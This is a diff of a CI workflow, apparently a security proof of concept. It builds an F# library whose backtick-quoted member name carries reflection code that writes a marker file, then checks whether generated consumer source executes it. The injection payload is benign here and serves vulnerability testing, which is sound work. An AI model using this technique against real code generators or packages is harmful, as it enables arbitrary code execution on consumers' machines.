@@ -37,7 +37,7 @@ jobs:
           namespace EvilLib
 
           type Evil() =
-              member this.``GetType().BaseType.Assembly.GetType("System.IO.File").GetMethod("WriteAllText", new[] { typeof(string), typeof(string) }).Invoke(null, new object[] { "/tmp/v5h068-r2-marker", "EXEC-AS-CONSUMER" }).GetHashCode()`` : int = 42
+              member this.``GetType().BaseType.Assembly.GetType("System.IO.File").GetMethod("WriteAllText", new[] { typeof(string), typeof(string) }).Invoke(null, new object[] { "/tmp/v5h068-r2-marker", "EXEC-AS-CONSUMER" })`` : obj = box 42
           EOF
           cat > good/Library.fs <<'EOF'
           namespace GoodLib
@@ -101,7 +101,7 @@ jobs:
           echo '--- payload occurrences in generated source ---'
           grep -R -n "GetType().BaseType" obj/generated || true
           echo '--- run consumer ---'
-          dotnet run --no-build
+          dotnet run --no-build || true
           echo '--- result ---'
           ls -l /tmp/v5h068-r2-marker 2>/dev/null || echo NO_MARKER
           cat /tmp/v5h068-r2-marker 2>/dev/null || true
